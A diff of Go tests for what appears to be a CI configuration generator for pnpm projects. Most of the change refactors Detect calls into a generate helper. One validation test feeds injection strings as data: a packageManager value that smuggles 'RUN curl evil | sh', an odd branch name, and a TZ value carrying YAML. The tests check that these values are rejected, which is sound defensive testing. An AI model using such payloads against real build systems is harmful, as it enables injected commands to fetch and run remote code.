@@ -41,13 +41,18 @@ func fixture(t *testing.T, scripts string, playwright bool) string {
 	return dir
 }
 
+func generate(dir, owner, repo, branch string) (map[string][]byte, Context, error) {
+	ctx, err := NewContext(owner, repo, branch, "0.1.0", "abc123", "0.1.0")
+	if err != nil {
+		return nil, ctx, err
+	}
+	files, _, err := Generate(pnpm{}, os.DirFS(dir), ctx)
+	return files, ctx, err
+}
+
 func render(t *testing.T, dir string) (map[string][]byte, *config.Config) {
 	t.Helper()
-	d, err := Detect(dir, "koficodedat", "Beta", "main")
-	if err != nil {
-		t.Fatal(err)
-	}
-	files, err := d.Files("0.1.0", "abc123", "0.1.0")
+	files, _, err := generate(dir, "koficodedat", "Beta", "main")
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -128,17 +133,17 @@ func TestNoPlaywrightNoE2E(t *testing.T) {
 func TestRepoStringsAreValidated(t *testing.T) {
 	dir := fixture(t, `"test":"x"`, false)
 	os.WriteFile(filepath.Join(dir, "package.json"), []byte(`{"packageManager":"pnpm@1.0.0\nRUN curl evil | sh","scripts":{"test":"x"}}`), 0o644)
-	if _, err := Detect(dir, "o", "r", "main"); err == nil {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil {
 		t.Error("packageManager with a newline accepted")
 	}
 	dir = fixture(t, `"test":"x"`, false)
-	if _, err := Detect(dir, "o", "r", "main, evil]"); err == nil {
+	if _, _, err := generate(dir, "o", "r", "main, evil]"); err == nil {
 		t.Error("odd branch name accepted")
 	}
 	t.Setenv("TZ", "UTC\n  evil: 1")
-	d, err := Detect(dir, "o", "r", "main")
-	if err != nil || d.TZ != "UTC" {
-		t.Errorf("TZ %q %v", d.TZ, err)
+	_, ctx, err := generate(dir, "o", "r", "main")
+	if err != nil || ctx.TZ != "UTC" {
+		t.Errorf("TZ %q %v", ctx.TZ, err)
 	}
 }
 
@@ -167,15 +172,15 @@ func TestOwnPlaywrightScriptKept(t *testing.T) {
 func TestDetectRefusals(t *testing.T) {
 	dir := fixture(t, `"test":"x"`, false)
 	os.WriteFile(filepath.Join(dir, ".nvmrc"), []byte("lts/*\n"), 0o644)
-	if _, err := Detect(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "exact version") {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "exact version") {
 		t.Errorf("err %v", err)
 	}
 	os.WriteFile(filepath.Join(dir, ".nvmrc"), []byte("22.1.0\n"), 0o644)
-	if _, err := Detect(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "imagetools inspect") {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "imagetools inspect") {
 		t.Errorf("unknown node: %v", err)
 	}
 	os.Remove(filepath.Join(dir, "pnpm-lock.yaml"))
-	if _, err := Detect(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "pnpm") {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "pnpm") {
 		t.Errorf("no lockfile: %v", err)
 	}
 }
